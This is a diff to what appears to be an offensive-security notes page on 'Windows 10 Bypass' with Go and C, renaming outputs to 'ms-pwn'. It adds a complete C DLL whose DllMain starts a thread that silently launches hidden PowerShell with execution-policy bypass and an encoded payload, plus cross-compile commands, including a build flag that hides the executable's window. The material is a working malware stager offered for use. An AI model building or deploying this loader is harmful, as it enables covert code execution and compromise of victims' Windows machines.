@@ -8,7 +8,7 @@ order: 6
 
 #  🖥️ Windows 10 Bypass With GO 
 Exploitation Video Example [here...](https://youtu.be/zM8EVJdErsc?si=uGHzpHG8HMlHIfjZ)
-### nano pleasesubscribe.go
+### nano pwn.go
 ```elixir
 package main
 import ("os/exec"; "net"; "time")
@@ -26,14 +26,70 @@ func main() {
 ### Compile it !
 ```elixir
 # Simple one
-GOOS=windows GOARCH=amd64 go build -o pleasesubscribe.exe pleasesubscribe.go
+GOOS=windows GOARCH=amd64 go build -o ms-pwn.exe pwn.go
 # Gui Application
-GOOS=windows GOARCH=amd64 CGO_ENABLED=0 go build -ldflags="-H windowsgui -s -w" -o pleasesubscribe.exe pleasesubscribe.go
+GOOS=windows GOARCH=amd64 CGO_ENABLED=0 go build -ldflags="-H windowsgui -s -w" -o ms-pwn.exe pwn.go
 ```
 -----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
 
 #  🖥️ Windows 10 Bypass With C
-### nano pleasesubscribe.c
+### nano pwn.c
+```elixir
+#include <windows.h>
+#include <stdio.h>
+#include <wchar.h>
+static const wchar_t *kEnc = L"$PUT_ENCODED_RAW-Data";
+static DWORD WINAPI StagerThread(LPVOID lpParam)
+{
+    (void)lpParam;
+
+    /* CreateProcessW may modify the command-line buffer, so copy the
+     * static literal into a writable local buffer. */
+    wchar_t cmd[4096];
+    _snwprintf_s(cmd, _countof(cmd), _TRUNCATE,
+        L"powershell.exe -NoP -sta -NonI -W Hidden -Exec Bypass -Enc %ls",
+        kEnc);
+
+    STARTUPINFOW si;
+    PROCESS_INFORMATION pi;
+    ZeroMemory(&si, sizeof(si));
+    ZeroMemory(&pi, sizeof(pi));
+    si.cb          = sizeof(si);
+    si.dwFlags     = STARTF_USESHOWWINDOW;
+    si.wShowWindow = SW_HIDE;
+
+    /* Fire-and-forget: do not wait for the child. */
+    if (CreateProcessW(NULL, cmd, NULL, NULL, FALSE,
+                       CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
+        CloseHandle(pi.hThread);
+        CloseHandle(pi.hProcess);
+    }
+    return 0;
+}
+
+BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID lpReserved)
+{
+    (void)lpReserved;
+
+    switch (reason) {
+    case DLL_PROCESS_ATTACH:
+        /* Run once per process, not once per thread. */
+        DisableThreadLibraryCalls(hModule);
+
+        /* Do not block under the loader lock; hand off to a worker thread. */
+        CreateThread(NULL, 0, StagerThread, NULL, 0, NULL);
+        break;
+
+    case DLL_PROCESS_DETACH:
+    case DLL_THREAD_ATTACH:
+    case DLL_THREAD_DETACH:
+    default:
+        break;
+    }
+    return TRUE;
+}
+```
+simple dll code..
 ```elixir
 #include <windows.h>
 
@@ -63,10 +119,10 @@ BOOL APIENTRY DllMain(
 ### Compile it !
 ```elixir
 # for x64
-x86_64-w64-mingw32-gcc pleasesubscribe.c --shared -o pleasesubscribe.dll
+x86_64-w64-mingw32-gcc pwn.c --shared -o  ms-pwn.dll
 
 # for x32
-i686-w64-mingw32-gcc pleasesubscribe.c -shared -o pleasesubscribe.dll
+i686-w64-mingw32-gcc pwn.c -shared -o ms-pwn.dll
 ```
 
 # 🎧 Destroying File Data
